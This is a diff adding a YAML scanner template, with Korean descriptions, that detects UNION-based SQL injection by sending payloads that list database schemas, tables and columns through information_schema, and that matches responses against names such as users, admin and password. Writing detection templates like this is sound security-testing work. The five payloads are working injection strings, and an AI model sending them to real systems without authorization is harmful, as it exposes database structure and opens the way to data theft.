@@ -1,0 +1,38 @@
+id: sqli-schema-enumeration
+
+info:
+  name: 'SQL Injection — Database Schema Enumeration via UNION'
+  severity: 'critical'
+  description: |
+    information_schema를 조회해 DB명·테이블명·컬럼명을 응답에
+    노출시키는 UNION 기반 스키마 열거 탐지.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "-1 UNION SELECT schema_name,NULL FROM information_schema.schemata--"
+  - "-1 UNION SELECT table_name,NULL FROM information_schema.tables--"
+  - "-1 UNION SELECT column_name,NULL FROM information_schema.columns LIMIT 1--"
+  - "-1 UNION SELECT table_name,NULL FROM information_schema.tables WHERE table_schema=database()--"
+  - "-1 UNION SELECT group_concat(table_name),NULL FROM information_schema.tables WHERE table_schema=database()--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'information_schema'
+      - 'performance_schema'
+      - 'mysql'                      # MySQL 기본 스키마
+      - 'users'
+      - 'admin'
+      - 'accounts'
+      - 'members'
+      - 'customers'
+
+  - type: regex
+    regex:
+      - '(users|admin|accounts|password|member|customer).*\|'  # 테이블 목록 나열
+      - 'information_schema\.(tables|columns)'
